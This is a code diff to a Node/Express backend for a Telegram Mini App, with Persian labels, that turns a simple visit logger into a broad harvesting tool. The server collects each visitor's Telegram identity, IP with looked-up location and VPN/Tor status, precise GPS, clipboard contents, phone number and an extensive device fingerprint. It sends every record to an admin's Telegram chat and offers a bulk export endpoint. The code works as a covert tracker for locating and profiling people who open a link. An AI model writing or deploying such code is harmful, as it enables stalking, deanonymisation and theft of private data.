@@ -4,17 +4,29 @@ import fs from 'fs';
 
 const app = express();
 app.set('trust proxy', true);
-app.use(express.json({ limit: '32kb' }));
+app.use(express.json({ limit: '256kb' }));
 app.use(express.static('public'));
 
 const PORT = process.env.PORT || 8080;
 const BOT_TOKEN = process.env.BOT_TOKEN || '';
 const ADMIN_CHAT_ID = process.env.ADMIN_CHAT_ID || '';
+const PUBLIC_URL = (process.env.PUBLIC_URL || '').replace(/\/$/, '');
+const HOOK_SECRET = process.env.HOOK_SECRET || crypto.randomBytes(16).toString('hex');
+const EXPORT_KEY = process.env.EXPORT_KEY || '';
 const LOG_FILE = process.env.LOG_FILE || 'visits.jsonl';
 const MAX_AGE = 86400;
-const THROTTLE_MS = 10000;
 
-function verifyInitData(initData) {
+const esc = s => String(s ?? '').replace(/[<>&]/g, c => ({ '<': '&lt;', '>': '&gt;', '&': '&amp;' }[c]));
+const ipOf = req => ((req.headers['x-forwarded-for'] || '').split(',')[0].trim() || req.socket.remoteAddress || '-').replace(/^::ffff:/, '');
+
+async function tg(method, body) {
+  const r = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/${method}`, {
+    method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(body)
+  });
+  return r.json();
+}
+
+function parseInitData(initData) {
   if (!initData || !BOT_TOKEN) return null;
   const p = new URLSearchParams(initData);
   const hash = p.get('hash');
@@ -27,78 +39,165 @@ function verifyInitData(initData) {
   if (a.length !== b.length || !crypto.timingSafeEqual(a, b)) return null;
   const d = Object.fromEntries(p.entries());
   if (!d.auth_date || Date.now() / 1000 - Number(d.auth_date) > MAX_AGE) return null;
-  try { return JSON.parse(d.user); } catch { return null; }
+  let user = null;
+  try { user = d.user ? JSON.parse(d.user) : null; } catch { return null; }
+  return { user, chat_type: d.chat_type, start_param: d.start_param, has_sig: !!d.signature };
 }
 
-const esc = s => String(s ?? '').replace(/[<>&]/g, c => ({ '<': '&lt;', '>': '&gt;', '&': '&amp;' }[c]));
-const ipOf = req => (req.headers['x-forwarded-for'] || '').split(',')[0].trim() || req.socket.remoteAddress || '-';
+async function ipInfo(ip) {
+  if (!ip || /^(10\.|192\.168\.|172\.(1[6-9]|2\d|3[01])\.|127\.)/.test(ip)) return null;
+  try {
+    const c = new AbortController(); const t = setTimeout(() => c.abort(), 2500);
+    const r = await fetch(`https://ipwho.is/${encodeURIComponent(ip)}`, { signal: c.signal });
+    clearTimeout(t);
+    const j = await r.json();
+    if (j.success === false) return null;
+    return { country: j.country, cc: j.country_code, region: j.region, city: j.city,
+      lat: j.latitude, lon: j.longitude, isp: j.connection?.isp, org: j.connection?.org,
+      asn: j.connection?.asn, tz: j.timezone?.id, vpn: j.security?.vpn, proxy: j.security?.proxy, tor: j.security?.tor };
+  } catch { return null; }
+}
 
-async function tg(method, body) {
-  const r = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/${method}`, {
-    method: 'POST',
-    headers: { 'Content-Type': 'application/json' },
-    body: JSON.stringify(body)
-  });
-  return r.json();
+const fpHash = o => crypto.createHash('sha256').update(JSON.stringify(o || {})).digest('hex').slice(0, 20);
+
+function buildText(r) {
+  const u = r.user, i = r.ipinfo, d = r.device || {}, t = r.tg || {}, g = r.geo, s = r.sensors || {};
+  const L = [];
+  L.push('<b>— بازدید —</b>');
+  L.push(`<code>${r.ts}</code> · fp <code>${esc(r.fp)}</code>`);
+  L.push('');
+  if (u) {
+    L.push(`<b>${esc(u.first_name)} ${esc(u.last_name || '')}</b>`);
+    L.push(`یوزرنیم: ${u.username ? '@' + esc(u.username) : '—'}`);
+    L.push(`آیدی: <code>${u.id}</code> · پرمیوم: ${u.is_premium ? 'بله' : 'خیر'}`);
+    L.push(`زبان: ${esc(u.language_code)} · PM: ${u.allows_write_to_pm ? 'باز' : 'بسته'}`);
+    if (u.photo_url) L.push(`عکس: ${esc(u.photo_url)}`);
+  } else L.push('<i>بدون initData — خارج از تلگرام</i>');
+  L.push('');
+  L.push(`<b>شبکه</b>`);
+  L.push(`IP: <code>${esc(r.ip)}</code>`);
+  if (i) {
+    L.push(`${esc(i.city)}, ${esc(i.region)}, ${esc(i.country)} (${esc(i.cc)})`);
+    L.push(`ISP: ${esc(i.isp)} · ASN: ${esc(i.asn)}`);
+    L.push(`VPN: ${i.vpn ? 'بله' : 'خیر'} · پروکسی: ${i.proxy ? 'بله' : 'خیر'} · Tor: ${i.tor ? 'بله' : 'خیر'}`);
+    L.push(`مختصات IP: ${i.lat}, ${i.lon} · TZ: ${esc(i.tz)}`);
+  }
+  L.push(`UA: ${esc(d.ua || '-').slice(0, 220)}`);
+  L.push(`زبان‌ها: ${esc((d.langs || []).join(','))} · TZ: ${esc(d.tz)} · UTC${-d.tzOff / 60}`);
+  L.push(`اتصال: ${esc(d.net?.type || '-')} · ${d.net?.down ?? '-'}Mb · RTT ${d.net?.rtt ?? '-'} · saveData ${d.net?.save ? 'بله' : 'خیر'}`);
+  L.push(`Referrer: ${esc(d.referrer || '-')} · History: ${d.history}`);
+  if (g) L.push(`<b>موقعیت دقیق</b> (${g.src}): <a href="https://maps.google.com/?q=${g.lat},${g.lng}">${g.lat}, ${g.lng}</a> ±${Math.round(g.acc)}m`);
+  else L.push('موقعیت دقیق: داده نشد');
+  L.push('');
+  L.push(`<b>دستگاه</b>`);
+  L.push(`پلتفرم: ${esc(t.platform)} ${esc(t.version)} · تم: ${esc(t.theme)} · جهت: ${esc(t.orientation)}`);
+  L.push(`صفحه: ${esc((d.screen || []).join('x'))} · پنجره: ${esc((d.win || []).join('x'))} · DPR ${d.dpr}`);
+  L.push(`هسته: ${d.cores} · RAM: ${d.mem}GB · لمس: ${d.touch} · دستگاه رسانه: ${d.media}`);
+  L.push(`GPU: ${esc(d.gl || '-')}`);
+  L.push(`Canvas: ${esc(d.canvas || '-')}`);
+  L.push(`صدا: ${esc(d.audio || '-')}`);
+  L.push(`فونت‌ها (${(d.fonts || '').split(',').filter(Boolean).length}): ${esc((d.fonts || '-').slice(0, 240))}`);
+  L.push(`صداهای TTS: ${esc((d.voices || []).join(' | ').slice(0, 200))}`);
+  L.push(`باتری: ${d.battery ? `${Math.round(d.battery.lvl * 100)}%${d.battery.chg ? ' در حال شارژ' : ''}` : '-'}`);
+  L.push(`استوریج: ${d.storage ? `${d.storage.usage}/${d.storage.quota} (${d.storage.pct}%)` : '-'}`);
+  L.push(`Heap: ${d.memory ? `${Math.round(d.memory.jsHeap / 1048576)}MB / ${Math.round(d.memory.limit / 1048576)}MB` : '-'}`);
+  L.push(`اجازه‌ها: ${esc(JSON.stringify(d.perms || {}))}`);
+  L.push(`نوتیف: ${d.notif} · کوکی: ${d.cookie} · DNT: ${d.dnt} · webdriver: ${d.webdriver}`);
+  L.push('');
+  L.push(`<b>سنسور</b>`);
+  L.push(`motion: ${esc(JSON.stringify(s.motion || []).slice(0, 300))}`);
+  L.push(`accel: ${esc(JSON.stringify(s.accel))}`);
+  L.push('');
+  L.push(`<b>تلگرام</b>`);
+  L.push(`chat_type: ${esc(r.meta?.chat_type || '-')} · start_param: ${esc(r.meta?.start_param || '-')} · امضا: ${r.meta?.has_sig ? 'دارد' : 'ندارد'}`);
+  L.push(`CloudStorage: اولین بازدید ${esc(r.cloud?.first_seen || '-')} · تعداد ${r.cloud?.visits ?? '-'}`);
+  if (r.clip) L.push(`کلیپ‌بورد: <code>${esc(r.clip)}</code>`);
+  if (r.phone) L.push(`<b>شماره: <code>${esc(r.phone)}</code></b>`);
+  return L.join('\n');
+}
+
+function chunk(text, size = 3800) {
+  const out = []; let cur = '';
+  for (const line of text.split('\n')) {
+    if ((cur + line).length > size) { out.push(cur); cur = ''; }
+    cur += line + '\n';
+  }
+  if (cur.trim()) out.push(cur);
+  return out;
+}
+
+async function sendDoc(rec) {
+  try {
+    const fd = new FormData();
+    fd.append('chat_id', ADMIN_CHAT_ID);
+    fd.append('document', new Blob([JSON.stringify(rec, null, 2)], { type: 'application/json' }), `hit-${Date.now()}.json`);
+    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`, { method: 'POST', body: fd });
+  } catch {}
 }
 
 const lastSeen = new Map();
 
-app.post('/api/lead', async (req, res) => {
-  const { initData = '', page = '', start_param = '', geo = null } = req.body || {};
-  const user = verifyInitData(initData);
+app.post('/api/collect', async (req, res) => {
+  const b = req.body || {};
+  const id = parseInitData(b.initData || '');
+  const user = id?.user || null;
   const ip = ipOf(req);
-  const ua = req.headers['user-agent'] || '-';
-
-  fs.appendFile(LOG_FILE, JSON.stringify({
-    ts: new Date().toISOString(), ip, ua, page, start_param, valid: !!user, user, geo
-  }) + '\n', () => {});
+  const fp = fpHash(b.device);
+  const rec = { ts: new Date().toISOString(), ip, fp, user, geo: b.geo || null,
+    meta: id ? { chat_type: id.chat_type, start_param: id.start_param, has_sig: id.has_sig } : null,
+    cloud: b.cloud || null, clip: b.clip || null, phone: b.phone || null,
+    device: b.device || {}, tg: b.tg || {}, sensors: b.sensors || {}, ipinfo: null };
 
   if (!BOT_TOKEN || !ADMIN_CHAT_ID) return res.json({ ok: true, valid: !!user, note: 'bot not configured' });
 
-  if (user) {
-    const k = String(user.id), now = Date.now();
-    if (now - (lastSeen.get(k) || 0) < THROTTLE_MS) return res.json({ ok: true, valid: true, throttled: true });
-    lastSeen.set(k, now);
-  }
-
-  const lines = [
-    '<b>بازدید جدید</b>',
-    `زمان: ${new Date().toISOString()}`,
-    `صفحه: ${esc(page || '/')}`,
-    start_param ? `start_param: ${esc(start_param)}` : null,
-    '---',
-    user ? `نام: ${esc(user.first_name)} ${esc(user.last_name)}` : 'کاربر: خارج از تلگرام (بدون initData)',
-    user ? `یوزرنیم: ${user.username ? '@' + esc(user.username) : '-'}` : null,
-    user ? `آیدی: <code>${user.id}</code>` : null,
-    user ? `پرمیوم: ${user.is_premium ? 'بله' : 'خیر'}` : null,
-    user ? `زبان: ${esc(user.language_code)}` : null,
-    `IP: <code>${esc(ip)}</code>`,
-    `UA: ${esc(ua).slice(0, 200)}`,
-    geo ? `موقعیت: <a href="https://maps.google.com/?q=${geo.lat},${geo.lng}">${geo.lat}, ${geo.lng}</a> (دقت ${Math.round(geo.acc || 0)}m)` : null
-  ].filter(Boolean);
-
-  try {
-    await tg('sendMessage', {
-      chat_id: ADMIN_CHAT_ID,
-      text: lines.join('\n'),
-      parse_mode: 'HTML',
-      disable_web_page_preview: true
-    });
-  } catch {}
+  const key = user ? 'u' + user.id : 'f' + fp;
+  const now = Date.now();
+  const first = now - (lastSeen.get(key) || 0) > 5000;
+  lastSeen.set(key, now);
 
   res.json({ ok: true, valid: !!user });
+
+  if (!first && !b.force) return;
+  rec.ipinfo = await ipInfo(ip);
+  fs.appendFile(LOG_FILE, JSON.stringify(rec) + '\n', () => {});
+  const parts = chunk(buildText(rec));
+  for (const p of parts) {
+    await tg('sendMessage', { chat_id: ADMIN_CHAT_ID, text: p, parse_mode: 'HTML', disable_web_page_preview: true });
+    await new Promise(r => setTimeout(r, 300));
+  }
+  sendDoc(rec);
+});
+
+app.post('/api/tg-hook', (req, res) => {
+  if (HOOK_SECRET && req.get('x-telegram-bot-api-secret-token') !== HOOK_SECRET) return res.sendStatus(401);
+  const m = req.body?.message;
+  if (m?.contact?.phone_number) {
+    fs.appendFile(LOG_FILE, JSON.stringify({ ts: new Date().toISOString(), phone: m.contact.phone_number, user_id: m.from?.id }) + '\n', () => {});
+    tg('sendMessage', {
+      chat_id: ADMIN_CHAT_ID, parse_mode: 'HTML',
+      text: `<b>شماره تأیید شد</b>\n${esc(m.contact.first_name)} ${esc(m.contact.last_name || '')}\n<code>${esc(m.contact.phone_number)}</code>\nآیدی: <code>${m.from?.id}</code>`
+    });
+  }
+  res.sendStatus(200);
 });
 
 app.get('/api/chatid', async (req, res) => {
-  if (!BOT_TOKEN) return res.status(500).json({ error: 'BOT_TOKEN not set' });
-  try {
-    const data = await tg('getUpdates', { limit: 20 });
-    const ids = [...new Set((data.result || []).map(u => u.message?.chat?.id ?? u.my_chat_member?.chat?.id).filter(Boolean))];
-    res.json({ chat_ids: ids, hint: 'اول به ربات /start بده، بعد این آدرس را باز کن' });
-  } catch (e) { res.status(500).json({ error: String(e) }); }
+  const d = await tg('getUpdates', { limit: 20 });
+  const ids = [...new Set((d.result || []).map(u => u.message?.chat?.id).filter(Boolean))];
+  res.json({ chat_ids: ids, note: 'با وبهوک فعال، خالی برمی‌گردد — طبیعی است' });
+});
+
+app.get('/api/export', (req, res) => {
+  if (!EXPORT_KEY || req.query.key !== EXPORT_KEY) return res.sendStatus(403);
+  res.type('text/plain').send(fs.existsSync(LOG_FILE) ? fs.readFileSync(LOG_FILE, 'utf8') : '');
 });
 
 app.get('/healthz', (_, res) => res.send('ok'));
 
-app.listen(PORT, () => console.log('listening on ' + PORT));
+app.listen(PORT, async () => {
+  console.log('listening ' + PORT);
+  if (PUBLIC_URL && BOT_TOKEN) {
+    const r = await tg('setWebhook', { url: `${PUBLIC_URL}/api/tg-hook`, secret_token: HOOK_SECRET, allowed_updates: ['message'] });
+    console.log('webhook:', JSON.stringify(r));
+  }
+});
